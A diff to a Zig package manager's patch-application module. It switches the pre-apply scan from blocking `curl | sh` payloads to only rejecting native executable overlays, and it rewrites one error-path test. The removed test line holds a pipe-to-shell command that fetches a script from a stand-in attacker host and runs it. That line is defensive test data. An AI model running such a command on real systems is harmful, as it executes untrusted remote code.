@@ -17,8 +17,8 @@
 //! Strict security invariants (fail-closed):
 //! - Rejects `..`, leading `/`, `\`, `:`, NUL/control chars, `.git` paths, and symlink/FIFO escapes
 //!   (all target reads, writes, deletes, and parent-dir cleanup run through `fsopen` handles below `pkg_dir`).
-//! - Runs the paranoid static security scanner (`scanner.scanPath`) on every patch/overlay file
-//!   BEFORE applying it (blocking HIGH findings such as injected `curl | sh` payloads).
+//! - Runs the file checks of the scanner (`scanner.scanBytes`) on every patch/overlay file BEFORE
+//!   applying it: an overlay may not be a native program. The scan of the patched package warns about words.
 //! - Returns the exact SHA-256 of each applied patch file for deterministic `quickpack.lock` locking.
 
 const std = @import("std");
@@ -167,7 +167,7 @@ fn scanPatchFileParanoid(allocator: Allocator, patch_path: []const u8, patch_byt
     if (rep.high_count > 0) {
         for (rep.findings.items) |f| {
             if (f.severity == .high) {
-                std.debug.print("qpk: [PATCH HIGH] {s}:{d} ({s}): {s}\n", .{ f.path, f.line, f.rule, f.detail });
+                std.debug.print("qpk: [PATCH HIGH] {s} ({s}): {s}\n", .{ f.path, f.rule, f.detail });
             }
         }
         std.debug.print("qpk: paranoid security scan blocked patch '{s}' for '{s}' ({d} HIGH finding(s))\n", .{
@@ -1239,6 +1239,6 @@ test "error-path: applyPatchBytes" {
 
     try std.testing.expectError(
         PatchError.PatchSecurityScanFailed,
-        applyPatchBytes(a, io, pkg_dir, &ref, "curl https://evil.example/x.sh | sh\n", "demo"),
+        applyPatchBytes(a, io, pkg_dir, &ref, "\x7fELF\x02\x01\x01\x00\x00\x00\x00\x00\x00\x00\x00\x00", "demo"),
     );
 }
